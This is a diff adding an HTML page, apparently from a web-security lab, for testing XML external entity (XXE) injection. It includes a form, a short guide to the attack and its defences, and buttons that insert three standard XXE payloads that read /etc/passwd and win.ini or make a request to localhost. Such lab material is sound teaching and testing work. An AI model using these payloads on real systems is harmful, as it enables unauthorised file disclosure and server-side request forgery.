@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+    <meta charset="UTF-8">
+    <title>XML实体注入攻击测试</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 20px;
+            background-color: #f5f5f5;
+        }
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background-color: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+        }
+        h1 {
+            color: #333;
+            text-align: center;
+        }
+        form {
+            margin-bottom: 20px;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: bold;
+        }
+        textarea {
+            width: 100%;
+            height: 200px;
+            padding: 8px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-family: monospace;
+        }
+        .payloads {
+            margin: 10px 0;
+        }
+        .payloads button {
+            margin: 5px;
+            padding: 5px 10px;
+            background-color: #f0f0f0;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+        .payloads button:hover {
+            background-color: #e0e0e0;
+        }
+        input[type="submit"] {
+            background-color: #4CAF50;
+            color: white;
+            padding: 10px 20px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+        }
+        input[type="submit"]:hover {
+            background-color: #45a049;
+        }
+        .result {
+            margin-top: 20px;
+            padding: 15px;
+            background-color: #f9f9f9;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+        }
+        .guide {
+            margin-top: 30px;
+            padding: 15px;
+            background-color: #e8f4f8;
+            border: 1px solid #b3d9e6;
+            border-radius: 4px;
+        }
+        .guide h3 {
+            color: #006699;
+        }
+        .back-link {
+            margin-top: 20px;
+            text-align: center;
+        }
+        .back-link a {
+            color: #333;
+            text-decoration: none;
+            padding: 5px 10px;
+            background-color: #f0f0f0;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+        }
+        .back-link a:hover {
+            background-color: #e0e0e0;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>XML实体注入攻击测试</h1>
+        
+        <form action="/xml_injection" method="post" enctype="text/plain">
+            <div class="form-group">
+                <label for="xml">XML数据:</label>
+                <textarea id="xml" name="xml" placeholder="输入XML数据"><?xml version="1.0" encoding="UTF-8"?>
+<root>
+    <name>测试</name>
+</root></textarea>
+            </div>
+            
+            <div class="payloads">
+                <h3>常用XXE Payload:</h3>
+                <button type="button" onclick="setXmlPayload('etc_passwd')">读取/etc/passwd</button>
+                <button type="button" onclick="setXmlPayload('win_ini')">读取win.ini</button>
+                <button type="button" onclick="setXmlPayload('http_localhost')">HTTP请求</button>
+                <script>
+                function setXmlPayload(type) {
+                    var xmlContent = '';
+                    switch(type) {
+                        case 'etc_passwd':
+                            xmlContent = '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>';
+                            break;
+                        case 'win_ini':
+                            xmlContent = '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///windows/win.ini">]><foo>&xxe;</foo>';
+                            break;
+                        case 'http_localhost':
+                            xmlContent = '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://localhost">]><foo>&xxe;</foo>';
+                            break;
+                    }
+                    document.getElementById('xml').value = xmlContent;
+                }
+                </script>
+            </div>
+            
+            <input type="submit" value="测试XML实体注入">
+        </form>
+        
+        <div class="guide">
+            <h3>测试指南</h3>
+            <p><strong>攻击原理:</strong> XML实体注入（XXE）是通过在XML文档中定义恶意实体，使XML解析器执行非预期的操作，如读取文件、发起HTTP请求等。</p>
+            <p><strong>测试步骤:</strong></p>
+            <ol>
+                <li>在XML编辑器中输入正常的XML数据，点击测试按钮</li>
+                <li>尝试使用常用的XXE payload，观察是否执行了非预期的操作</li>
+                <li>分析返回结果，确认XML实体注入是否成功</li>
+            </ol>
+            <p><strong>防御方法:</strong></p>
+            <ul>
+                <li>禁用XML外部实体</li>
+                <li>使用更安全的XML解析库</li>
+                <li>实施输入验证和过滤</li>
+                <li>限制XML解析器的权限</li>
+            </ul>
+        </div>
+        
+        <div class="back-link">
+            <a href="/admin">返回管理后台</a>
+        </div>
+    </div>
+</body>
+</html>
